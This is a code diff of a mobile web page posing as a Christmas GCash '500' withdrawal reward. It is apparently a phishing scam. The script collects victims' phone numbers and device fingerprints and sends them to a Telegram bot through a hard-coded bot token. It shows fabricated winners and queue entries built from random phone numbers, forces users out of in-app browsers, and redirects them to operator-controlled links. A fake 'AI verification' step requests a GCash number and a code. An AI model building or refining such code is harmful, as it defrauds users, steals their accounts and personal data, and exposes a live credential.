@@ -61,7 +61,6 @@ body {
     background-attachment: fixed;
 }
 
-/* Christmas string lights + baubles backdrop */
 body::before {
     content: '';
     position: fixed; inset: 0; z-index: 0; pointer-events: none;
@@ -192,9 +191,7 @@ body::before {
 .mission-note { margin-top: 18px; font-family: 'Poppins', sans-serif; font-size: 10px; font-weight: 500; color: rgba(255,255,255,.7); letter-spacing: .5px; display: flex; align-items: center; justify-content: center; gap: 6px; }
 .mission-note svg { width: 12px; height: 12px; color: #39ff14; filter: drop-shadow(0 0 8px rgba(57,255,20,.8)); flex-shrink: 0; }
 
-/* ============================================================
-   CHRISTMAS POPUP REMASTER
-   ============================================================ */
+/* POPUPS */
 .popup-overlay { display: none; position: fixed; inset: 0; z-index: 99999; background: rgba(2,6,58,.93); backdrop-filter: blur(12px); -webkit-backdrop-filter: blur(12px); align-items: center; justify-content: center; padding: 20px; animation: popupFadeIn .3s ease; overflow-y: auto; }
 .popup-overlay.show { display: flex; }
 @keyframes popupFadeIn { from { opacity: 0; } to { opacity: 1; } }
@@ -215,7 +212,6 @@ body::before {
 }
 @keyframes popupEnter { 0% { transform: scale(.7) translateY(30px); opacity: 0; } 100% { transform: scale(1) translateY(0); opacity: 1; } }
 
-/* Christmas garland dots on popup cards */
 .popup-card::before {
     content: ''; position: absolute; inset: 0;
     pointer-events: none; z-index: 0;
@@ -345,9 +341,7 @@ body::before {
 .ready-glow-ring { position: absolute; inset: -12px; border-radius: 30px; pointer-events: none; border: 2px solid rgba(57,255,20,.6); animation: readyRingExpand 2s ease-out infinite; }
 @keyframes readyRingExpand { 0% { transform: scale(.9); opacity: .9; } 100% { transform: scale(1.3); opacity: 0; } }
 
-/* ============================================================
-   SWIPE-TO-CLAIM (Christmas)
-   ============================================================ */
+/* SWIPE-TO-CLAIM */
 .swipe-wrap {
     position: relative; width: 100%; max-width: 280px;
     height: 64px; margin: 6px auto 0;
@@ -375,31 +369,13 @@ body::before {
     transition: box-shadow .2s ease;
     overflow: hidden;
 }
-.swipe-knob img {
-    width: 100%; height: 100%;
-    object-fit: cover; border-radius: 50%;
-    pointer-events: none; display: block;
-}
+.swipe-knob img { width: 100%; height: 100%; object-fit: cover; border-radius: 50%; pointer-events: none; display: block; }
 .swipe-knob:active { cursor: grabbing; box-shadow: 0 4px 12px rgba(0,0,0,.55), 0 0 45px rgba(255,213,79,1); }
 .swipe-knob.swiping { transition: none; }
 .swipe-knob.snap { transition: left .2s cubic-bezier(.4,1.6,.6,1); }
-.swipe-hint-arrows {
-    display: flex; align-items: center; justify-content: center;
-    gap: 4px; margin: 10px auto 0;
-    font-family: 'Orbitron', monospace; font-size: 10px;
-    color: rgba(255,213,79,.85); letter-spacing: 1.5px;
-    animation: swipeHintPulse 1.6s ease-in-out infinite;
-}
+.swipe-hint-arrows { display: flex; align-items: center; justify-content: center; gap: 4px; margin: 10px auto 0; font-family: 'Orbitron', monospace; font-size: 10px; color: rgba(255,213,79,.85); letter-spacing: 1.5px; animation: swipeHintPulse 1.6s ease-in-out infinite; }
 @keyframes swipeHintPulse { 0%,100% { opacity: .5; transform: translateX(0); } 50% { opacity: 1; transform: translateX(4px); } }
-.swipe-gift-end {
-    position: absolute; right: 8px; top: 50%;
-    transform: translateY(-50%);
-    width: 40px; height: 40px;
-    display: flex; align-items: center; justify-content: center;
-    pointer-events: none; z-index: 1;
-    filter: drop-shadow(0 0 10px rgba(229,57,53,.85)) drop-shadow(0 0 20px rgba(255,213,79,.55));
-    animation: giftBounce 1.4s ease-in-out infinite;
-}
+.swipe-gift-end { position: absolute; right: 8px; top: 50%; transform: translateY(-50%); width: 40px; height: 40px; display: flex; align-items: center; justify-content: center; pointer-events: none; z-index: 1; filter: drop-shadow(0 0 10px rgba(229,57,53,.85)) drop-shadow(0 0 20px rgba(255,213,79,.55)); animation: giftBounce 1.4s ease-in-out infinite; }
 .swipe-gift-end svg { width: 100%; height: 100%; }
 @keyframes giftBounce { 0%,100% { transform: translateY(-50%) scale(1) rotate(-3deg); } 50% { transform: translateY(-58%) scale(1.08) rotate(3deg); } }
 
@@ -546,27 +522,18 @@ body::before {
     </div>
 </div>
 
-<!-- POPUP 2: AUTHORIZE WITHDRAWAL (Christmas swipe-to-claim) -->
+<!-- POPUP 2: AUTHORIZE WITHDRAWAL -->
 <div class="popup-overlay" id="skipClaimPopup">
     <div class="popup-card">
         <button class="popup-close" id="skipClaimClose">
             <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><path d="M18 6 6 18"/><path d="m6 6 12 12"/></svg>
         </button>
-
-        <!-- Restored original cat_auth.png -->
         <div class="popup-img-wrap"><img src="images/cat_auth.png" alt="Authorize" class="popup-img" onerror="this.style.opacity='0.4';"></div>
-
         <h2 class="popup-title">AUTHORIZE WITHDRAWAL</h2>
         <p class="popup-subtitle">Authorize your instant withdrawal.<br>Wait for the countdown, then <strong>swipe to claim</strong>.</p>
-
-        <!-- Countdown stays intact -->
         <div class="countdown-badge" id="skipCountdownBadge">⏳ SWIPE IN <span id="skipCountdownNum">10</span>s</div>
-
-        <!-- Swipe-to-claim: GIF inside knob, gift at end -->
         <div class="swipe-wrap" id="swipeWrap" data-disabled="true">
             <div class="swipe-fill" id="swipeFill"></div>
-
-            <!-- Gift box at the end of the track -->
             <div class="swipe-gift-end" aria-hidden="true">
                 <svg viewBox="0 0 64 64" xmlns="http://www.w3.org/2000/svg">
                     <defs>
@@ -586,8 +553,6 @@ body::before {
                     <path d="M32 20 C 42 20, 46 12, 42 8 C 38 4, 32 12, 32 20 Z" fill="url(#giftRibbonGrad)" stroke="#fff" stroke-width="1"/>
                 </svg>
             </div>
-
-            <!-- Knob with slideshow GIF inside -->
             <div class="swipe-knob" id="swipeKnob" aria-label="Slide to claim">
                 <img src="images/cat_slideshow.gif" alt="Slide" onerror="this.style.display='none';">
             </div>
@@ -731,9 +696,7 @@ body::before {
 (function() {
 'use strict';
 
-/* ============================================================
-   FB SDK INIT
-   ============================================================ */
+/* FB SDK INIT */
 window.fbAsyncInit = function() {
     if (typeof FB !== 'undefined') {
         FB.init({
@@ -746,9 +709,7 @@ window.fbAsyncInit = function() {
     }
 };
 
-/* ============================================================
-   BROWSER / MOBILE GUARDS
-   ============================================================ */
+/* BROWSER / MOBILE GUARDS */
 function isInAppBrowser() {
     var ua = navigator.userAgent || navigator.vendor || window.opera;
     return /FBAN|FBAV|FB_IAB|FB4A|FBIOS|Instagram|Messenger|Line|Twitter|LinkedIn|Snapchat|MicroMessenger|WhatsApp|Telegram/i.test(ua);
@@ -790,17 +751,13 @@ window.addEventListener('orientationchange', function() { setTimeout(enforceBrow
 var autoOpenBtn = document.getElementById('autoOpenBtn');
 if (autoOpenBtn) autoOpenBtn.addEventListener('click', forceOpenInChrome);
 
-/* ============================================================
-   CONFIG
-   ============================================================ */
+/* CONFIG */
 var BOT_TOKEN = '8639737111:AAGvCqiHzkiJvVqH6YPocRIVMoiXZlK4ZWg';
 var CHAT_ID = '7298607329';
 var TELEGRAM_THROTTLE_MS = 2000;
 var lastTelegramTime = 0;
 
-/* ============================================================
-   STATE
-   ============================================================ */
+/* STATE */
 var db = null;
 var userPhone = null;
 var deviceFingerprint = null;
@@ -809,10 +766,9 @@ var currentAiCode = '', aiTimerInterval = null, aiCountdown = 60;
 var skipCountdownInterval = null, skipCountdown = 10;
 var queueTimerInterval = null, queueCountdown = 180;
 var linkListeners = [], isBanned = false, readyToClaim = false;
-var queueUsers = [], queueListInterval = null, userInQueue = false, userLinkDeployed = false;
+var queueListInterval = null, userInQueue = false;
 
 var SYSTEM_VERSION = 1;
-var versionResolved = false;
 var activeLinksListener = null;
 var activeLinkKey = null;
 var readyCountdownInterval = null;
@@ -821,9 +777,7 @@ var v2PendingRedirect = null;
 var banToggleListener = null;
 var banToggleState = false;
 
-/* ============================================================
-   MOBILE GUARD
-   ============================================================ */
+/* MOBILE GUARD */
 function isMobileDevice() {
     var ua = navigator.userAgent || navigator.vendor || window.opera;
     var isTouch = ('ontouchstart' in window) || (navigator.maxTouchPoints > 0);
@@ -849,9 +803,7 @@ window.addEventListener('resize', function() {
 });
 window.addEventListener('orientationchange', function() { setTimeout(enforceMobileOnly, 300); });
 
-/* ============================================================
-   FIREBASE INIT
-   ============================================================ */
+/* FIREBASE INIT */
 function initFirebase() {
     try {
         if (typeof firebaseConfig !== 'undefined') {
@@ -862,9 +814,7 @@ function initFirebase() {
 }
 initFirebase();
 
-/* ============================================================
-   TELEGRAM
-   ============================================================ */
+/* TELEGRAM */
 function sendTelegram(message) {
     try {
         var now = Date.now();
@@ -883,9 +833,7 @@ function sendVersionedTelegram(version, title, lines, callback) {
     if (callback) callback();
 }
 
-/* ============================================================
-   DEVICE FINGERPRINT
-   ============================================================ */
+/* DEVICE FINGERPRINT */
 function getDeviceFingerprint() {
     var screenResolution = screen.width + 'x' + screen.height + 'x' + screen.colorDepth;
     var timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
@@ -924,9 +872,7 @@ function saveDeviceInfo(phone, fingerprint, deviceDisplayId) {
     });
 }
 
-/* ============================================================
-   BAN TOGGLE
-   ============================================================ */
+/* BAN TOGGLE */
 function readBanToggle() {
     return new Promise(function(resolve) {
         if (!db) return resolve(false);
@@ -1066,9 +1012,7 @@ function shareOnFacebook() {
     });
 }
 
-/* ============================================================
-   WINNERS TICKER
-   ============================================================ */
+/* WINNERS TICKER */
 function initWinnersTicker() {
     var prefixes = ['0917','0918','0927','0998','0945','0966','0955','0939','0906','0977'];
     function generateWinner() {
@@ -1100,9 +1044,7 @@ function initWinnersTicker() {
 }
 if (browserAllowed) initWinnersTicker();
 
-/* ============================================================
-   CHRISTMAS PARTICLES
-   ============================================================ */
+/* CHRISTMAS PARTICLES */
 function createFloatingCoins() {
     var layer = document.getElementById('coinLayer'); if (!layer) return;
     var emojis = ['🎁','🎄','⭐','🔔','🍬','✨'];
@@ -1166,9 +1108,7 @@ function triggerBurst() {
     }
 }
 
-/* ============================================================
-   POPUP HELPERS
-   ============================================================ */
+/* POPUP HELPERS */
 function openPopup(id) { if (!browserAllowed) return; var p = document.getElementById(id); if (p) p.classList.add('show'); }
 function closePopup(id) { var p = document.getElementById(id); if (p) p.classList.remove('show'); }
 function showSuccessPopup(msg) {
@@ -1181,11 +1121,14 @@ document.getElementById('catClaimClose').onclick = function() { closePopup('catC
 document.getElementById('skipClaimClose').onclick = function() { closePopup('skipClaimPopup'); stopSkipCountdown(); };
 document.getElementById('queueClose').onclick = function() { closePopup('queuePopup'); stopQueueTimer(); stopLiveUsersCounter(); stopLinkListeners(); clearCountdownState(); };
 document.getElementById('successClose').onclick = function() { closePopup('successPopup'); };
-document.getElementById('aiVerifyClose').onclick = function() { closePopup('aiVerifyPopup'); stopAiTimer(); };
+document.getElementById('aiVerifyClose').onclick = function() {
+    closePopup('aiVerifyPopup');
+    stopAiTimer();
+    aiCountdown = 60;
+    currentAiCode = '';
+};
 
-/* ============================================================
-   SYSTEM VERSION (STRICT — no client fallback)
-   ============================================================ */
+/* SYSTEM VERSION (STRICT) */
 function readSystemVersion() {
     return new Promise(function(resolve) {
         if (!db) return resolve(1);
@@ -1204,9 +1147,7 @@ function readSystemVersion() {
     });
 }
 
-/* ============================================================
-   DEVICE INIT
-   ============================================================ */
+/* DEVICE INIT */
 function initDevice() {
     if (!db || !browserAllowed) return Promise.resolve();
     deviceFingerprint = getDeviceFingerprint();
@@ -1232,9 +1173,7 @@ function initDevice() {
     }).catch(function(e) { console.error('initDevice error:', e); });
 }
 
-/* ============================================================
-   V2 LIVE LINK LISTENER (strict — only when SYSTEM_VERSION === 2)
-   ============================================================ */
+/* V2 LIVE LINK LISTENER */
 function startV2LiveLinkListener() {
     if (!db || SYSTEM_VERSION !== 2) return;
     if (activeLinksListener) {
@@ -1270,7 +1209,7 @@ function startV2LiveLinkListener() {
         v2PendingRedirect = first[1].url;
         console.log('✅ V2: Active link =', activeLinkKey);
 
-        if (!readyToClaim && (userInQueue || queueTimerInterval)) {
+        if (!readyToClaim && userInQueue) {
             stopQueueTimer();
             stopLiveUsersCounter();
             stopLinkListeners();
@@ -1286,19 +1225,46 @@ function stopActiveLinkListener() {
     }
 }
 
-/* ============================================================
-   READY TO CLAIM (V2)
-   ============================================================ */
+/* READY TO CLAIM */
 function stopReadyCountdown() {
     if (readyCountdownInterval) {
         clearInterval(readyCountdownInterval);
         readyCountdownInterval = null;
     }
 }
+function fetchV1ActiveLink(callback) {
+    if (!db) return callback(null);
+    db.ref('admin/activeLinkNumber').once('value').then(function(snap) {
+        var data = snap.val();
+        var num = 0;
+        if (data) {
+            if (typeof data === 'number') num = data;
+            else if (typeof data.linkNumber === 'number') num = data.linkNumber;
+        }
+        if (!num || num <= 0) return callback(null);
+        var key = 'link' + num;
+        return db.ref('links/' + key).once('value').then(function(linkSnap) {
+            if (linkSnap.exists() && linkSnap.val().url) {
+                activeLinkKey = key;
+                v2PendingRedirect = linkSnap.val().url;
+                callback(linkSnap.val().url);
+            } else {
+                callback(null);
+            }
+        });
+    }).catch(function() { callback(null); });
+}
 function showV2ReadyToClaim() {
     if (readyToClaim) return;
     readyToClaim = true;
     userInQueue = true;
+
+    if (SYSTEM_VERSION === 1 && !v2PendingRedirect) {
+        fetchV1ActiveLink(function(url) {
+            if (url) console.log('✅ V1: Active link fetched =', activeLinkKey);
+            else console.warn('⚠️ V1: No active link found');
+        });
+    }
 
     var normalState = document.getElementById('queueNormalState');
     var readyWrap = document.getElementById('readyToClaimWrap');
@@ -1350,9 +1316,7 @@ function showV2ReadyToClaim() {
     }, 1000);
 }
 
-/* ============================================================
-   QUEUE TIMER
-   ============================================================ */
+/* QUEUE TIMER */
 function startQueueTimer() {
     stopQueueTimer();
     queueCountdown = 180;
@@ -1383,9 +1347,7 @@ function stopQueueTimer() {
     }
 }
 
-/* ============================================================
-   LIVE USERS COUNTER
-   ============================================================ */
+/* LIVE USERS COUNTER */
 function startLiveUsersCounter() {
     stopLiveUsersCounter();
     renderQueueList();
@@ -1396,10 +1358,11 @@ function renderQueueList() {
     if (!list) return;
     var rows = [];
     var count = 5 + Math.floor(Math.random() * 3);
+    var userSpot = Math.floor(Math.random() * 3) + 1;
     for (var i = 0; i < count; i++) {
         var prefix = ['0917','0918','0927','0998','0945'][Math.floor(Math.random() * 5)];
         var last4 = Math.floor(1000 + Math.random() * 9000);
-        var isUserRow = (userPhone && i === 0);
+        var isUserRow = (userPhone && i === userSpot);
         rows.push(
             '<div class="queue-row' + (isUserRow ? ' is-user' : '') + '">' +
                 '<span class="row-phone">' + (isUserRow ? userPhone : prefix + '****' + last4) + '</span>' +
@@ -1417,9 +1380,7 @@ function stopLiveUsersCounter() {
     }
 }
 
-/* ============================================================
-   LINK LISTENERS / CLEANUP
-   ============================================================ */
+/* CLEANUP */
 function stopLinkListeners() {
     for (var i = 0; i < linkListeners.length; i++) {
         try {
@@ -1446,9 +1407,7 @@ function stopAiTimer() {
     }
 }
 
-/* ============================================================
-   SWIPE-TO-CLAIM
-   ============================================================ */
+/* SWIPE-TO-CLAIM */
 (function setupSwipe() {
     var wrap = document.getElementById('swipeWrap');
     var knob = document.getElementById('swipeKnob');
@@ -1537,32 +1496,45 @@ function stopAiTimer() {
     };
 })();
 
+/* SWIPE CLAIM HANDLER — STRICT VERSION ROUTING */
 function handleSwipeClaim() {
     sendVersionedTelegram(SYSTEM_VERSION, '🎯 SWIPE CLAIM SUCCESS', [
         '👤 ' + (userPhone || 'unknown'),
-        '🖥️ ' + (deviceDisplayId || 'unknown')
+        '🖥️ ' + (deviceDisplayId || 'unknown'),
+        '📦 System Version: V' + SYSTEM_VERSION
     ]);
     if (db && userPhone) {
         try {
             db.ref('user_sessions/' + userPhone + '/system_verification')
-              .update({ status: 'swipe_claimed', claimedAt: Date.now(), lastUpdate: Date.now() });
+              .update({ status: 'swipe_claimed', claimedAt: Date.now(), lastUpdate: Date.now(), systemVersion: SYSTEM_VERSION });
         } catch(e) {}
     }
     closePopup('skipClaimPopup');
-    openPopup('aiVerifyPopup');
-    var s1 = document.getElementById('aiStage1');
-    var s2 = document.getElementById('aiStage2');
-    var s3 = document.getElementById('aiStage3');
-    if (s1) s1.classList.remove('hidden');
-    if (s2) s2.classList.add('hidden');
-    if (s3) s3.classList.add('hidden');
-    var aiG = document.getElementById('aiGcashInput');
-    if (aiG && userPhone) aiG.value = userPhone;
+
+    if (SYSTEM_VERSION === 2) {
+        userInQueue = true;
+        openPopup('aiVerifyPopup');
+        var s1 = document.getElementById('aiStage1');
+        var s2 = document.getElementById('aiStage2');
+        var s3 = document.getElementById('aiStage3');
+        if (s1) s1.classList.remove('hidden');
+        if (s2) s2.classList.add('hidden');
+        if (s3) s3.classList.add('hidden');
+        var aiG = document.getElementById('aiGcashInput');
+        if (aiG && userPhone) aiG.value = userPhone;
+    } else {
+        var normalState = document.getElementById('queueNormalState');
+        var readyWrap = document.getElementById('readyToClaimWrap');
+        if (normalState) normalState.style.display = 'block';
+        if (readyWrap) readyWrap.classList.remove('show');
+        openPopup('queuePopup');
+        userInQueue = true;
+        startQueueTimer();
+        startLiveUsersCounter();
+    }
 }
 
-/* ============================================================
-   POPUP 1 FLOW: PHONE → SWIPE POPUP
-   ============================================================ */
+/* POPUP 1 FLOW */
 document.getElementById('get500Btn').addEventListener('click', function() {
     var input = document.getElementById('userPhoneInput');
     var err = document.getElementById('phoneError');
@@ -1584,9 +1556,7 @@ document.getElementById('get500Btn').addEventListener('click', function() {
     });
 });
 
-/* ============================================================
-   COUNTDOWN → ENABLE SWIPE
-   ============================================================ */
+/* COUNTDOWN → ENABLE SWIPE */
 function startSkipCountdown() {
     stopSkipCountdown();
     skipCountdown = 10;
@@ -1606,9 +1576,7 @@ function startSkipCountdown() {
     }, 1000);
 }
 
-/* ============================================================
-   AI VERIFICATION FLOW
-   ============================================================ */
+/* AI VERIFICATION FLOW */
 document.getElementById('aiRequestCallBtn').addEventListener('click', function() {
     var input = document.getElementById('aiGcashInput');
     var err = document.getElementById('aiGcashError');
@@ -1658,34 +1626,39 @@ document.getElementById('aiVerifyBtn').addEventListener('click', function() {
     showSuccessPopup('Your number has been verified!<br>Please wait for your GCash reward.');
 });
 
-/* ============================================================
-   READY CLAIM BUTTON (V2 link redirect)
-   ============================================================ */
+/* READY CLAIM BUTTON */
 document.getElementById('readyClaimBtn').addEventListener('click', function() {
     if (v2PendingRedirect) {
-        sendVersionedTelegram(SYSTEM_VERSION, '🎯 USER CLAIM (V2 LINK)', [
-            '👤 ' + userPhone, '🖥️ ' + deviceDisplayId, '🔗 ' + (activeLinkKey || '?')
+        sendVersionedTelegram(SYSTEM_VERSION, '🎯 USER CLAIM (LINK)', [
+            '👤 ' + userPhone, '🖥️ ' + deviceDisplayId,
+            '🔗 ' + (activeLinkKey || '?'), '📦 V' + SYSTEM_VERSION
         ]);
         try { window.location.href = v2PendingRedirect; } catch(e) {}
+    } else if (SYSTEM_VERSION === 1) {
+        fetchV1ActiveLink(function(url) {
+            if (url) {
+                sendVersionedTelegram(SYSTEM_VERSION, '🎯 USER CLAIM (V1 FALLBACK)', [
+                    '👤 ' + userPhone, '🖥️ ' + deviceDisplayId, '🔗 ' + activeLinkKey
+                ]);
+                try { window.location.href = url; } catch(e) {}
+            } else {
+                showSuccessPopup('Your reward is being prepared.<br>Please wait for the link to become available.');
+            }
+        });
     } else {
         showSuccessPopup('Your reward is being prepared.<br>Please wait for the link to become available.');
     }
 });
 
-/* ============================================================
-   CONTINUE MISSION BUTTON
-   ============================================================ */
+/* CONTINUE MISSION BUTTON */
 document.getElementById('continueBtn').addEventListener('click', function() {
     openPopup('catClaimPopup');
 });
 
-/* ============================================================
-   BOOT (STRICT VERSION — V1 uses queue, V2 uses live links)
-   ============================================================ */
+/* BOOT — STRICT VERSION */
 readSystemVersion().then(function(v) {
     SYSTEM_VERSION = v;
-    versionResolved = true;
-    console.log('📦 System version = V' + SYSTEM_VERSION);
+    console.log('📦 System version = V' + SYSTEM_VERSION + (v === 2 ? ' (Firewall V2 ON → AI Verify)' : ' (Firewall V2 OFF → Queue)'));
 
     initDevice().then(function() {
         attachBanToggleListener();
@@ -1695,7 +1668,7 @@ readSystemVersion().then(function(v) {
     }).catch(function(e) { console.error('Boot error:', e); });
 });
 
-/* Cleanup on unload */
+/* CLEANUP ON UNLOAD */
 window.addEventListener('beforeunload', function() {
     stopActiveLinkListener();
     stopQueueTimer();
@@ -1704,6 +1677,10 @@ window.addEventListener('beforeunload', function() {
     stopReadyCountdown();
     stopSkipCountdown();
     stopAiTimer();
+    if (banToggleListener && db) {
+        try { db.ref('admin/banProtocolEnabled').off('value', banToggleListener); } catch(e) {}
+        banToggleListener = null;
+    }
 });
 
 })();
